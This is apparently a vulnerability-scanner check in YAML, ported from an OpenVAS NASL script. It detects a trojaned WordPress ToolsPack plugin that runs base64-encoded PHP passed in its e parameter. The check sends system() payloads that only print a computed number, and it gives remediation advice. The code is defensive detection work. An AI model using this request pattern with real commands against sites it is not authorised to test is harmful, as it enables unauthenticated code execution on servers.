@@ -1,0 +1,116 @@
+# WordPress ToolsPack plugin (backdoored copy) — ToolsPack.php e parameter remote code execution (no CVE)
+#
+# A trojaned copy of the ToolsPack plugin exposes wp-content/plugins/ToolsPack/ToolsPack.php, which base64-decodes
+# its e parameter and runs it as PHP, so a request carrying system('<command>'); runs a shell command as the
+# web server user.
+#
+# Detection (QoD 97), per install folder (/wordpress, /wp, /blog, web root):
+#   GET <dir>/wp-content/plugins/ToolsPack/ToolsPack.php?e=<base64>, where the decoded code is
+#   system('echo NOCTIS$((A-B))'); with A and B random six-digit numbers. Only a server that ran the code prints
+#   NOCTIS followed by the difference A-B, a value that is never sent, so a page that reflects the request cannot
+#   match. If the shell lacks $((..)) the proof is retried with `expr A - B`.
+# The command only prints a number; nothing is written on the target. Because it executes a command the feed is
+# tagged intrusive (category rce).
+#
+# Source: Greenbone/OpenVAS NASL 2012/gb_wordpress_toolspack_backdoor_2012.nasl
+# (OID 1.3.6.1.4.1.25623.1.0.103445, GPL-2.0-only). The NASL runs a stock command and matches its fixed output;
+# this feed prints a computed value instead. No CVE is assigned to this issue.
+uid: b92785a5-db2a-47c2-bd8d-3b8dc72df18d
+name: "WordPress ToolsPack plugin backdoor remote code execution"
+description: |
+  A trojaned copy of the WordPress ToolsPack plugin base64-decodes the e parameter of
+  wp-content/plugins/ToolsPack/ToolsPack.php and executes it as PHP, which lets an unauthenticated
+  attacker run operating system commands on the web server.
+
+  Under /wordpress, /wp, /blog and the web root, the check requests ToolsPack.php with code that prints NOCTIS
+  followed by the difference of two random numbers, computed by the shell (and, if that gives no proof, by
+  expr). The finding fires only when that difference comes back, which proves the code ran; a page that echoes
+  the request cannot produce it. The code only prints a number and writes nothing.
+cves: []
+severity: critical
+category: rce
+confidence_base: 0.30
+tags: [wordpress, toolspack, backdoor, rce, command-injection, pre-auth, intrusive]
+services: [http, https]
+author: noctis
+version: "1.0.0"
+references:
+  - "https://www.securityfocus.com/bid/53366"
+  # Greenbone/OpenVAS NASL: 2012/gb_wordpress_toolspack_backdoor_2012.nasl
+
+steps:
+  - id: build
+    action: script
+    code: |
+      let a = rand_int(800000, 999999);
+      let b = rand_int(100000, 299999);
+      let d = a - b;
+      let pre = "/wp-content/plugins/ToolsPack/ToolsPack.php?e=";
+      let e1 = base64_encode("system('echo NOCTIS$((" + a + "-" + b + "))');");
+      let e2 = base64_encode("system('echo NOCTIS`expr " + a + " - " + b + "`');");
+      e1 = str_replace(str_replace(str_replace(e1, "+", "%2B"), "/", "%2F"), "=", "%3D");
+      e2 = str_replace(str_replace(str_replace(e2, "+", "%2B"), "/", "%2F"), "=", "%3D");
+      #{ want: "NOCTIS" + d, p1: pre + e1, p2: pre + e2 }
+    store_as: q
+
+  - id: init-hit
+    action: set_var
+    var_name: res
+    var_value: {ok: false}
+    loop:
+      var: dir
+      over: ["/wordpress", "/wp", "/blog", ""]
+
+  - id: init-r1
+    action: set_var
+    var_name: r1
+    var_value: {status: 0, body: ""}
+
+  - id: init-r2
+    action: set_var
+    var_name: r2
+    var_value: {status: 0, body: ""}
+
+  - id: run1
+    action: http_request
+    method: GET
+    port: "{{port}}"
+    path: "{{dir}}{{q.p1}}"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 20
+    store_as: r1
+
+  - id: run2
+    action: http_request
+    method: GET
+    port: "{{port}}"
+    path: "{{dir}}{{q.p2}}"
+    condition: 'r1.status != 0 && !(r1.status == 200 && type_of(r1.body) == "string" && stridx(r1.body, q.want) >= 0)'
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 20
+    store_as: r2
+
+  - id: check
+    action: script
+    code: |
+      let b1 = if type_of(r1.body) == "string" { r1.body } else { "" };
+      let b2 = if type_of(r2.body) == "string" { r2.body } else { "" };
+      #{ ok: (r1.status == 200 && stridx(b1, q.want) >= 0) || (r2.status == 200 && stridx(b2, q.want) >= 0) }
+    store_as: res
+
+  - id: report
+    action: match
+    source: res.ok
+    pattern: "^true$"
+    condition: "res.ok"
+    on_match:
+      finding:
+        title: "WordPress ToolsPack plugin backdoor remote code execution"
+        description: "ToolsPack.php under {{dir}}/wp-content/plugins/ToolsPack ran code passed in its e parameter: the page printed the difference of two random numbers that was computed on the server and never sent, which proves unauthenticated command execution."
+        remediation: "Remove the ToolsPack plugin, treat the site as compromised (restore from a clean backup, rotate credentials) and review the web root for other backdoors."
+        confidence_delta: 0.65
+        qod: 97
+        evidence: "GET {{dir}}/wp-content/plugins/ToolsPack/ToolsPack.php?e=<base64 of system('echo NOCTIS<A-B>');> returned the server-computed value {{q.want}}"
+      stop: true
